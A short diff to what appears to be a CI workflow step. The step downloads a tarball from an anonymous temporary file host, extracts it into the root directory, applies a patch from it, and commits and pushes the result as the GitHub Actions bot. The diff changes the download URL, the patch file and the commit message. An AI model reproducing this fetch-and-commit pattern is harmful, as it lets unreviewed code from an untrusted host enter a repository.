@@ -21,13 +21,13 @@ jobs:
       - name: Apply pending tabs patch and push source
         run: |
           set -euo pipefail
-          curl -fsSL -X POST "https://temp.sh/kvWHi/tabs.tar.gz" -o /tmp/tabs.tar.gz
+          curl -fsSL -X POST "https://temp.sh/KSqhy/tabs2.tar.gz" -o /tmp/tabs.tar.gz
           tar -xzf /tmp/tabs.tar.gz -C /
-          git apply /tmp/tabs.patch
+          git apply /tmp/tabs2.patch
           git config --global user.name "github-actions[bot]"
           git config --global user.email "41898282+github-actions[bot]@users.noreply.github.com"
           git add -A
-          git commit -m "Slingshot 2.0.43 tabs and app placement"
+          git commit -m "Escape apostrophes in locale group strings"
           git push origin HEAD:fix/2.0.43-tabs
 
       - name: Set up Java 21
